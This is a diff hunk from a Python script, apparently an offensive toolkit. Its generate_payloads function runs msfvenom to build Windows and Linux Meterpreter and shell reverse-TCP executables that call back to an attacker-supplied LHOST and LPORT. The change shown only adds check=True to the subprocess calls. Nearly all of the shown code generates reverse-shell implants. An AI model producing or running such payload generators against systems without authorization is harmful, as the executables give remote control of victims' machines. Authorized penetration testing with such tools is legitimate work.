@@ -70,30 +70,30 @@ def generate_payloads(lhost_ip, machine_type, base_dir):
         print(f"Generating Windows payloads with LHOST={lhost_ip} LPORT={lport}")
         # Windows Meterpreter reverse TCP
         payload_cmd = f"msfvenom -p windows/meterpreter/reverse_tcp LHOST={lhost_ip} LPORT={lport} -f exe > {payloads_dir}/windows_meterpreter.exe"
-        subprocess.run(payload_cmd, shell=True)
+        subprocess.run(payload_cmd, shell=True, check=True)
         
         # Windows shell reverse TCP
         payload_cmd = f"msfvenom -p windows/shell_reverse_tcp LHOST={lhost_ip} LPORT={lport} -f exe > {payloads_dir}/windows_shell.exe"
-        subprocess.run(payload_cmd, shell=True)
+        subprocess.run(payload_cmd, shell=True, check=True)
         
     elif machine_type == "Linux":
         print(f"Generating Linux payloads with LHOST={lhost_ip} LPORT={lport}")
         # Linux Meterpreter reverse TCP
         payload_cmd = f"msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST={lhost_ip} LPORT={lport} -f elf > {payloads_dir}/linux_meterpreter.elf"
-        subprocess.run(payload_cmd, shell=True)
+        subprocess.run(payload_cmd, shell=True, check=True)
         
         # Linux shell reverse TCP
         payload_cmd = f"msfvenom -p linux/x86/shell_reverse_tcp LHOST={lhost_ip} LPORT={lport} -f elf > {payloads_dir}/linux_shell.elf"
-        subprocess.run(payload_cmd, shell=True)
+        subprocess.run(payload_cmd, shell=True, check=True)
         
     else:
         print(f"Unknown machine type: {machine_type}")
         print("Generating generic payloads...")
         # Generate both Windows and Linux payloads
         payload_cmd = f"msfvenom -p windows/meterpreter/reverse_tcp LHOST={lhost_ip} LPORT={lport} -f exe > {payloads_dir}/windows_meterpreter.exe"
-        subprocess.run(payload_cmd, shell=True)
+        subprocess.run(payload_cmd, shell=True, check=True)
         payload_cmd = f"msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST={lhost_ip} LPORT={lport} -f elf > {payloads_dir}/linux_meterpreter.elf"
-        subprocess.run(payload_cmd, shell=True)
+        subprocess.run(payload_cmd, shell=True, check=True)
     
     print(f"\nPayloads saved to: {payloads_dir}")
     print(f"To set up a listener, run:")
